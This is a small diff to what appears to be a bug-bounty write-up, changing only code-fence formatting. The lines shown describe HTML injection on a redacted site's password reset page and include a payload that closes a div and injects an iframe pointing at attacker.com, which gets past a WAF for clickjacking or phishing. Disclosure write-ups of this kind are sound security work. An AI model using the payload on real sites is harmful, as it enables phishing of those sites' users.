@@ -12,7 +12,7 @@ balancing (`</div>`) succeeded → iframe injection (clickjacking/phishing).
 3. Password reset page — no error param visible in normal flow
 4. Manually added error param from login page:
 
-   ```
+   ```text
    https://sub.redacted.com/reset?error=test
    ```
 
@@ -20,7 +20,7 @@ balancing (`</div>`) succeeded → iframe injection (clickjacking/phishing).
 
 5. HTML tag balancing (XSS blocked by WAF):
 
-   ```
+   ```text
    ?error=</div><iframe src="https://attacker.com">
    ```
 
